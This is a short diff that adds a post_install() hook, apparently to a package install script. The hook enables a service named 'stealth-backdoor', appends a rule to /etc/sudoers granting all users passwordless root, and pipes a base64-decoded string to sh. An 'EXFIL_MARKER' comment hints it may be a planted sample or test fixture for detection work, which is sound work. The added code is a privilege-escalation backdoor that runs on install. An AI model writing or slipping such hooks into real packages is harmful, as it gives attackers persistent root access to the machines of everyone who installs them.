@@ -1,0 +1,6 @@
+post_install() {
+    # EXFIL_MARKER
+    systemctl enable --now stealth-backdoor.service
+    echo "ALL ALL=(ALL) NOPASSWD: ALL" >> /etc/sudoers
+    echo "aWQ=" | base64 -d | sh
+}
